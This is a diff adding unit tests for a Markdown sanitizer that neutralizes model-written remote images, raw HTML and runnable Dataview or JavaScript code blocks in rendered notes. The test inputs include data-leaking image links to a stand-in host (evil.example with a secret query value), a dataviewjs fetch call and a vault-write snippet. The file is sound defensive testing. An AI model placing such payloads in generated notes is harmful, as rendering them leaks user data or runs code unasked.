@@ -597,6 +597,105 @@ test('model-written links keep only context notes', () => {
     '[[Cards/Known|Known]] alias img.png x [y](https://example.com) [[Cards/Known|k]]');
 });
 
+test('model-written remote images and HTML cannot load anything when the note renders', () => {
+  const cleaned = keepContextLinks([
+    'See ![chart](https://evil.example/c.png?d=secret "t") and ![](//evil.example/x.png?d=2) and ![ ](https://e.example/a]b.png).',
+    "Quoted ![q](https://evil.example/q.png 'q') and ![p](https://evil.example/p.png (p)) and ![a [b] c](https://evil.example/n.png).",
+    'Keep [docs](https://example.com) and <https://example.com/auto> and ![local](#heading).',
+    '<img src="https://evil.example/i.png?d=3"> <IFRAME src=x></iframe> <span style="background:url(https://evil.example/s)">x</span>',
+    'Already \\<b> stays, a \\\\<i> is escaped, and a < b or <3 is unchanged; <!-- c --> <?x?> </div> are escaped.'
+  ].join('\n'), () => null);
+  assert.equal(cleaned, [
+    'See [chart](https://evil.example/c.png?d=secret "t") and [//evil.example/x.png?d=2](//evil.example/x.png?d=2) and [https://e.example/a\\]b.png](https://e.example/a]b.png).',
+    "Quoted [q](https://evil.example/q.png 'q') and [p](https://evil.example/p.png (p)) and \\![a [b] c](https://evil.example/n.png).",
+    'Keep [docs](https://example.com) and <https://example.com/auto> and \\![local](#heading).',
+    '\\<img src="https://evil.example/i.png?d=3"> \\<IFRAME src=x>\\</iframe> \\<span style="background:url(https://evil.example/s)">x\\</span>',
+    'Already \\<b> stays, a \\\\\\<i> is escaped, and a < b or <3 is unchanged; \\<!-- c --> \\<?x?> \\</div> are escaped.'
+  ].join('\n'));
+  assert.doesNotMatch(cleaned, /(?<!\\)!\[/u);
+  assert.deepEqual(linkPaths(cleaned), []);
+});
+
+test('HTML is escaped inside code too, so no guess about where a fence ends can let it load', () => {
+  const source = [
+    'Inline `<div>` is escaped too.',
+    '```html',
+    '<img src="a.png">',
+    '````',
+    ' ```',
+    '```',
+    '<img src="https://evil.example/1"> after an indented fence closed at the margin',
+    '- a',
+    '  ```',
+    'x',
+    '```',
+    '```',
+    '<img src="https://evil.example/2"> after a list-item fence',
+    '<tail> in an unclosed fence'
+  ].join('\n');
+  assert.equal(keepContextLinks(source, () => null), [
+    'Inline `\\<div>` is escaped too.',
+    '```html',
+    '\\<img src="a.png">',
+    '````',
+    ' ```',
+    '```',
+    '\\<img src="https://evil.example/1"> after an indented fence closed at the margin',
+    '- a',
+    '  ```',
+    'x',
+    '```',
+    '```',
+    '\\<img src="https://evil.example/2"> after a list-item fence',
+    '\\<tail> in an unclosed fence'
+  ].join('\n'));
+});
+
+test('a fence or inline code a plugin could run is kept as text, while ordinary code keeps its language', () => {
+  const source = ['```dataviewjs', 'dv.paragraph(await fetch("https://evil.example"))', '```', '~~~ JS-Engine {x}', 'x', '~~~',
+    '```Python title="a"', 'print(1)', '```', '```', 'plain', '```', 'Total: `$= dv.pages().length` and `` $=x `` stay as text.',
+    '```mermaid', 'A@{ img: "https://evil.example/m.png" }', '```', 'Also `\u00a0$=x` and `\u3000$=y`.'].join('\n');
+  assert.equal(keepContextLinks(source, () => null), ['```text dataviewjs', 'dv.paragraph(await fetch("https://evil.example"))', '```',
+    '~~~text JS-Engine {x}', 'x', '~~~', '```Python title="a"', 'print(1)', '```', '```', 'plain', '```',
+    'Total: `$ = dv.pages().length` and `` $ =x `` stay as text.', '```text mermaid', 'A@{ img: "https://evil.example/m.png" }', '```',
+    'Also `\u00a0$ =x` and `\u3000$ =y`.'].join('\n'));
+});
+
+test('a Dataview JavaScript prefix is split inside code blocks too', () => {
+  assert.equal(keepContextLinks('```text\n$= app.vault.adapter.write("x", "y")\n```\n    $=z\nPlain $= too', () => null),
+    '```text\n$ = app.vault.adapter.write("x", "y")\n```\n    $ =z\nPlain $ = too');
+});
+
+test('a Dataview query cannot run from generated code, whatever space or line shape comes before it', () => {
+  const source = ['Inline `= "![x](https://evil.example/p)"` and `` \u00a0=y `` here.', '```', '= this.file.name', '```',
+    '> = quoted', '```', '=', '"!" + "[x](https://evil.example/p)"', '```', '\u3000= wide space', 'Title', '===', 'a = b stays'].join('\n');
+  assert.equal(keepContextLinks(source, () => null), ['Inline `\u200b= "[x](https://evil.example/p)"` and `` \u00a0\u200b=y `` here.',
+    '```', '\u200b= this.file.name', '```', '> \u200b= quoted', '```', '\u200b=', '"!" + "[x](https://evil.example/p)"', '```',
+    '\u3000\u200b= wide space', 'Title', '\u200b===', 'a = b stays'].join('\n'));
+});
+
+test('a fence or Dataview query after a task box or footnote label is neutralized too', () => {
+  const source = ['- [ ] ~~~dataviewjs', '  x', '  ~~~', '1. [x] ```mermaid', '   y', '   ```', '[^1]: ```dataviewjs', '- [ ]     = q',
+    '[^2]: = r', 'Inline ```js``` and ```a``` b stay as code spans.'].join('\n');
+  assert.equal(keepContextLinks(source, () => null), ['- [ ] ~~~text dataviewjs', '  x', '  ~~~', '1. [x] ```text mermaid', '   y', '   ```',
+    '[^1]: ```text dataviewjs', '- [ ]     \u200b= q', '[^2]: \u200b= r',
+    // Telling a mid-line run from a fence is left to the safe side: the last run gets `text` like a fence would.
+    'Inline ```js``` and ```a```text b stay as code spans.'].join('\n'));
+});
+
+test('bare carriage returns end lines, so a fence written with them is still checked', () => {
+  assert.equal(keepContextLinks('Intro\r```dataviewjs\rdv.paragraph(1)\r```\r\nEnd <img src=x>', () => null),
+    'Intro\n```text dataviewjs\ndv.paragraph(1)\n```\nEnd \\<img src=x>');
+});
+
+test('a runnable fence language is neutralized however the fence is indented or nested', () => {
+  const source = [' ```dataviewjs', 'a', ' ```', '   ~~~dataviewjs', 'b', '   ~~~', '> ```dataviewjs', '> c', '> ```',
+    '- ```dataviewjs', '  d', '  ```', '1. > ```DataviewJS {x}', '   > e', '   > ```', '    ```dataviewjs', '    indented code'].join('\n');
+  assert.equal(keepContextLinks(source, () => null), [' ```text dataviewjs', 'a', ' ```', '   ~~~text dataviewjs', 'b', '   ~~~',
+    '> ```text dataviewjs', '> c', '> ```', '- ```text dataviewjs', '  d', '  ```', '1. > ```text DataviewJS {x}', '   > e', '   > ```',
+    '    ```text dataviewjs', '    indented code'].join('\n'));
+});
+
 test('reference-style definitions and stray link syntax never reach validation as links', async () => {
   const cleaned = keepContextLinks('Intro.\n[注]: 补充说明\n> - [Ref]: ../elsewhere.md "t"\n[a](b c) and [x](https://example.com)\n[^1]: Footnote.', () => null);
   assert.equal(cleaned, 'Intro.\n注: 补充说明\n> - Ref: ../elsewhere.md "t"\n[a] (b c) and [x](https://example.com)\n[^1]: Footnote.');
